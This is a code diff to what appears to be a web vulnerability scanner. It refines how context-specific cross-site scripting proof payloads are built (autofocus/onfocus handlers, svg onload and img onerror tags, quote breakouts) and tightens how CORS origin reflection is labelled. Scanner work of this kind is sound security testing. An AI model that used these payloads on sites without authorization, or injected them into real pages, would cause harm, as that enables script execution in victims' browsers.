@@ -7,6 +7,7 @@ import {
   type RedirectPosition,
   SEVERITY_ORDER,
   type EncodingVariant,
+  type CorsExposure,
   type JsTrap,
   type RawQueryCache,
 } from "#core/types";
@@ -184,22 +185,28 @@ function nameSeparator(chars: string[]): string | undefined {
 
 function tagNamePayload(chars: string[]): string | undefined {
   const sepText = nameSeparator(chars);
-  if (sepText && chars.includes(EQUALS)) {
-    return `img${sepText}src=x${sepText}onerror=alert(1)${sepText}x`;
+  if (!sepText || !chars.includes(EQUALS)) {
+    return undefined;
   }
-  return undefined;
+  // A "/" does not end the unquoted value before it, so one attribute has to do.
+  return sepText === SLASH ? `svg/onload=alert(1)` : `img src=x onerror=alert(1) x`;
 }
 
 function attributeNamePayload(chars: string[], context: string): string | undefined {
-  const isPartial = context.toLowerCase().includes(PARTIAL_MARK);
+  if (!chars.includes(EQUALS)) {
+    return undefined;
+  }
   const sepText = nameSeparator(chars);
-  if (sepText && chars.includes(EQUALS)) {
-    return `x${sepText}onfocus=alert(1)${sepText}autofocus${sepText}x`;
+  if (sepText === SPACE) {
+    return `x tabindex=1 autofocus onfocus=alert(1) x`;
   }
-  if (!isPartial && chars.includes(EQUALS)) {
-    return `onfocus=alert(1)`;
+  // A "/" only separates attributes after a quoted value.
+  if (sepText && hasQuoteChar(chars)) {
+    const quote = breakingQuote(context, chars);
+    return `x/tabindex=${quote}1${quote}/autofocus/onfocus=${quote}alert(1)${quote}/x`;
   }
-  return undefined;
+  const isPartial = context.toLowerCase().includes(PARTIAL_MARK);
+  return isPartial ? undefined : `onfocus=alert(1)`;
 }
 
 function nameOrDataBlockPayload(
@@ -238,6 +245,7 @@ interface ReflectionInput {
   isJsResponse?: boolean | undefined;
   jsTrap?: JsTrap | undefined;
   variants?: Variants | undefined;
+  corsExposure?: CorsExposure | undefined;
 }
 
 function hasLtChar(chars: string[]): boolean {
@@ -573,7 +581,9 @@ function headerAssessment(input: ReflectionInput): string | undefined {
     return "CSP bypass";
   }
   if (hdrLower.includes(ACAO_HEADER)) {
-    return "CORS misconfiguration";
+    return input.corsExposure
+      ? "CORS misconfiguration"
+      : "Echoed origin: nothing shows it can read more than anyone can fetch directly";
   }
   return "Response header reflection";
 }
@@ -817,19 +827,24 @@ function jsSinkAssessment(context: string, chars: string[]): string {
 
 // A handler that needs no click: the tabindex makes any element take the focus, and the last
 // attribute takes in what follows the value.
-const FOCUS_HANDLER = "tabindex=1 autofocus onfocus=alert(1) x=";
+const FOCUS_HANDLER = "tabindex=1 autofocus onfocus=alert(1)";
+const NEW_TAG = "<svg/onload=alert(1)>";
 
 function quotedBreakoutPayload(quote: string): string {
-  return `${quote} ${FOCUS_HANDLER}${quote}`;
+  return `${quote} ${FOCUS_HANDLER} x=${quote}`;
 }
 
-// Without a space, only a new tag written without one runs script.
+function canOpenTag(chars: string[]): boolean {
+  return chars.includes(GREATER_THAN) && hasLtChar(chars);
+}
+
+// The handler and a new tag, where both can be sent: a <meta> or <link> takes no focus, and a
+// new tag is text after an <iframe> and dropped in a <frameset>.
 function unquotedBreakoutPayload(chars: string[]): string | undefined {
-  if (chars.includes(SPACE)) {
-    return `x ${FOCUS_HANDLER}`;
+  if (!chars.includes(SPACE)) {
+    return canOpenTag(chars) ? `x>${NEW_TAG}` : undefined;
   }
-  const canOpenTag = chars.includes(GREATER_THAN) && hasLtChar(chars);
-  return canOpenTag ? `x><svg/onload=alert(1)>` : undefined;
+  return canOpenTag(chars) ? `x ${FOCUS_HANDLER}>${NEW_TAG}` : `x ${FOCUS_HANDLER} x=`;
 }
 
 function htmlSinkPayload(context: string, chars: string[]): string | undefined {
@@ -1269,19 +1284,17 @@ function attributeEndPayload(input: ReflectionInput): PayloadMatch | undefined {
   return {
     payload: isUnquotedLabel(context)
       ? unquotedBreakoutPayload(chars)
-      : quotedBreakoutPayload(breakingQuote(context, chars)),
+      : quotedAttributePayload(context, chars),
   };
 }
 
-// A new tag where one can be opened: it runs whatever the element, and a <meta> takes no focus.
+// With a new tag where one can be opened (see unquotedBreakoutPayload).
 function quotedAttributePayload(context: string, chars: string[]): string | undefined {
   if (!hasQuoteChar(chars)) {
     return undefined;
   }
   const quote = breakingQuote(context, chars);
-  return hasLtChar(chars) && chars.includes(GREATER_THAN)
-    ? `${quote}><img src=x onerror=alert(1)>`
-    : quotedBreakoutPayload(quote);
+  return canOpenTag(chars) ? `${quote} ${FOCUS_HANDLER}>${NEW_TAG}` : quotedBreakoutPayload(quote);
 }
 
 function attributePayload({
@@ -1655,6 +1668,7 @@ function reflectionInput(param: AnalyzedReflectedParameter): ReflectionInput {
     isJsResponse: param.isJsResponse,
     jsTrap: param.jsTrap,
     variants: param.variants,
+    corsExposure: param.corsExposure,
   };
 }
 
@@ -1962,6 +1976,11 @@ function canInjectCsp(chars: string[]): boolean {
   return chars.includes(SEMICOLON) || chars.includes(SINGLE_QUOTE) || chars.includes(STAR);
 }
 
+// Without credentials or a private host, an echoed origin reads only what is public.
+function corsLabel(names: Set<string>, param: AnalyzedReflectedParameter): string | undefined {
+  return names.has(ACAO_HEADER) && param.corsExposure ? "CORS Misconfiguration" : undefined;
+}
+
 function headerVulnLabel(param: AnalyzedReflectedParameter): string | undefined {
   const names = new Set(lowerHeaders(param.headers));
   if (isOpenRedirect(names, param.redirectPosition)) {
@@ -1974,10 +1993,7 @@ function headerVulnLabel(param: AnalyzedReflectedParameter): string | undefined 
   if (names.has(CSP_HEADER) && canInjectCsp(chars)) {
     return "CSP Injection";
   }
-  if (names.has(ACAO_HEADER)) {
-    return "CORS Misconfiguration";
-  }
-  return undefined;
+  return corsLabel(names, param);
 }
 
 function headerContextLabel(param: AnalyzedReflectedParameter): string {
